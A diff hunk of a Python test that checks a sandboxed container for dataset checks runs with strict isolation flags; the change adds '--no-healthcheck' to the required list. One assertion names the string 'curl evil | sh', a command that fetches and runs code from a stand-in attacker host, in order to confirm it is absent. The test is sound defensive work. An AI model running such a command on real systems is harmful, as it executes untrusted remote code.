@@ -124,7 +124,7 @@ def test_checks_run_isolated_with_only_dataset_commands(monkeypatch):
         assert argv[argv.index("--entrypoint") + 2].startswith("forge-m5-snapshot-")
         assert argv[argv.index("--entrypoint") + 3:] == command
         assert "curl evil | sh" not in " ".join(argv)
-        for flag in ("--network=none", "--read-only", "--cap-drop=ALL", "--security-opt=no-new-privileges", "--pull=never"):
+        for flag in ("--network=none", "--read-only", "--cap-drop=ALL", "--security-opt=no-new-privileges", "--pull=never", "--no-healthcheck"):
             assert flag in argv
         assert argv[argv.index("--user") + 1] == "65534:65534"
         assert argv[argv.index("--pids-limit") + 1] == "64"
